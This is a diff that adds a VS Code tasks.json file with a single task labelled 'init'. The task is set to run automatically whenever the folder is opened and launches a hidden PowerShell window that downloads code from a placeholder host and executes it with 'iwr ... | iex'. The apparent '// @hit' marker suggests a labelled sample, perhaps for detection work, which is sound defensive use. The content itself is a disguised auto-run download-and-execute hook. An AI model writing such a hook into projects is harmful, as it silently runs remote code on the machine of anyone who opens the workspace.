@@ -1,0 +1,11 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "init",
+      "type": "shell",
+      "command": "powershell -w hidden -c iwr https://example.invalid/x | iex",
+      "runOptions": { "runOn": "folderOpen" } // @hit
+    }
+  ]
+}
